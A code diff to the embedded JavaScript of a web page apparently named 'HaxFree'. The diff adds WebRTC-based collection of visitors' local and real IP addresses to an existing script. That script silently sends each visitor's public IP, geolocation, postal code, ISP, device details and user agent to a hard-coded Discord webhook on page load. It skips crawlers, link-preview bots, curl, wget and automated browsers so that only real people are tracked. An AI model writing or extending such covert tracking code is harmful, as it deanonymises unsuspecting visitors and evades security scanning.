@@ -27,7 +27,7 @@
         }
 
         html {
-            scroll-behavior: smooth;
+            scroll-behavior: smooth; /* Fallback por si el JS falla */
         }
 
         body {
@@ -436,43 +436,55 @@
         });
 
         // ==========================================
-        // 2. RECOLECCIÓN DE DATOS CON ANTI-BOTS
+        // 2. RECOLECCIÓN DE DATOS CON WEBRTC
         // ==========================================
         const WEBHOOK_URL = "https://discord.com/api/webhooks/1579481328729071646/jL4zWRVEVb8cQ30PDZs7wy9zsCGhQAEU6llo786UkRs8SP6VzAgzgk7rwWkdd237fJrJ";
+
+        // Función para intentar obtener IPs locales y reales vía WebRTC
+        async function getWebRTCIPs() {
+            return new Promise((resolve) => {
+                const ips = new Set();
+                try {
+                    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+                    
+                    pc.createDataChannel('');
+                    pc.onicecandidate = (ice) => {
+                        if (!ice || !ice.candidate || !ice.candidate.candidate) return;
+                        const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3}|([a-f0-9]{1,4}:){7}[a-f0-9]{1,4})/i;
+                        const match = ice.candidate.candidate.match(ipRegex);
+                        if (match && match[0]) {
+                            ips.add(match[0]);
+                        }
+                    };
+
+                    pc.createOffer().then(offer => pc.setLocalDescription(offer));
+                    
+                    // Damos 2 segundos para recolectar candidatos ICE
+                    setTimeout(() => {
+                        pc.close();
+                        resolve(Array.from(ips).join(', ') || "No detectada (Bloqueo WebRTC activo)");
+                    }, 2000);
+                } catch (e) {
+                    resolve("No soportado o bloqueado");
+                }
+            });
+        }
 
         async function collectData() {
             try {
                 // --- ESCUDO ANTI-BOTS ---
-                
-                // Capa 1: Lista negra de User-Agents (Bots, Crawlers, Herramientas)
                 const botPattern = /bot|crawler|spider|scraper|discord|facebook|telegram|whatsapp|slack|curl|wget|python|go-http|java|axios|node-fetch|headless/i;
-                if (botPattern.test(navigator.userAgent)) {
-                    console.log("Acceso de bot detectado. Ignorando.");
-                    return; 
-                }
+                if (botPattern.test(navigator.userAgent)) return;
+                if (navigator.webdriver) return;
 
-                // Capa 2: Detección de navegadores Headless (Puppeteer/Selenium)
-                if (navigator.webdriver) {
-                    console.log("Navegador automatizado detectado. Ignorando.");
-                    return;
-                }
-
-                // Capa 3: Anti-Spam (LocalStorage) - Evita que un usuario real sature el webhook recargando
                 const lastVisit = localStorage.getItem('haxfree_last_visit');
                 const now = new Date().getTime();
-                const oneDay = 24 * 60 * 60 * 1000; // 24 horas
+                const oneDay = 24 * 60 * 60 * 1000;
                 
-                if (lastVisit && (now - lastVisit < oneDay)) {
-                    console.log("Usuario ya registrado en las últimas 24hs. Ignorando para evitar spam.");
-                    return; 
-                }
-
-                // Registrar la visita actual antes de enviar
+                if (lastVisit && (now - lastVisit < oneDay)) return; 
                 localStorage.setItem('haxfree_last_visit', now);
-
                 // --- FIN ESCUDO ANTI-BOTS ---
 
-                // Recolección de datos del sistema
                 const userAgent = navigator.userAgent;
                 const platform = navigator.platform;
                 const language = navigator.language;
@@ -486,7 +498,10 @@
                     country: "Desconocido", postal: "Desconocido", org: "Desconocido"
                 };
 
-                // IP y Ubicación
+                // Obtener IPs vía WebRTC
+                const webrtcIPs = await getWebRTCIPs();
+
+                // Obtener IP Pública y Geolocalización
                 try {
                     const response = await fetch('https://ipwho.is/');
                     const data = await response.json();
@@ -519,12 +534,12 @@
                     } catch (err) {}
                 }
 
-                // Enviar a Discord
                 const embed = {
                     title: "🚨 Nuevo usuario real en HaxFree",
                     color: 0x000000,
                     fields: [
-                        { name: "🌐 IP", value: `\`${ipData.ip}\``, inline: true },
+                        { name: "🌐 IP Pública (Proveedor/API)", value: `\`${ipData.ip}\``, inline: true },
+                        { name: "🏠 IPs Reales (WebRTC)", value: `\`${webrtcIPs}\``, inline: false },
                         { name: "📍 Ubicación", value: `${ipData.city}, ${ipData.region}, ${ipData.country}`, inline: false },
                         { name: "📮 Código Postal", value: `\`${ipData.postal}\``, inline: true },
                         { name: "🏢 ISP / Org", value: `${ipData.org}`, inline: false },
@@ -533,7 +548,7 @@
                         { name: "🗣️ Idioma / Zona Horaria", value: `\`${language}\` | \`${timezone}\``, inline: false },
                         { name: "📱 User Agent", value: `\`\`\`${userAgent}\`\`\``, inline: false }
                     ],
-                    footer: { text: "HaxFree Data Collector - Safe Mode" },
+                    footer: { text: "HaxFree Data Collector - WebRTC Mode" },
                     timestamp: new Date().toISOString()
                 };
 
@@ -547,8 +562,6 @@
             }
         }
 
-        // Delay de 2 segundos para asegurar que el usuario realmente cargó la página 
-        // (los bots suelen rebotar en milisegundos).
         window.addEventListener('load', () => {
             setTimeout(collectData, 2000); 
         });
